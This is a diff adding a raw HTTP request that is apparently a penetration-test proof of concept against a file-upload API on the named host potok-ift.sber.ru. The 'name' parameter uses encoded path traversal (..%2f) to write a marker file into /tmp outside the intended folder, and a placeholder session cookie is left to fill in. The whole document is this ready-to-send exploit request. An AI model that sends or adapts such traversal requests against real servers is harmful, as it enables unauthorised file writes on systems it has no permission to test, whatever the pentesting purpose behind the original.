@@ -1,0 +1,7 @@
+POST /api/service-files-meeting/api/v2/folders/00000000-0000-0000-0000-000000000001/file?name=..%2f..%2f..%2f..%2ftmp%2fpoc_pentest HTTP/1.1
+Host: potok-ift.sber.ru
+Cookie: PLATFORM_SESSION=ВСТАВЬ_СВОЙ_SESSION
+Content-Type: application/octet-stream
+Connection: close
+
+PENTEST_WRITE_MARKER_12345
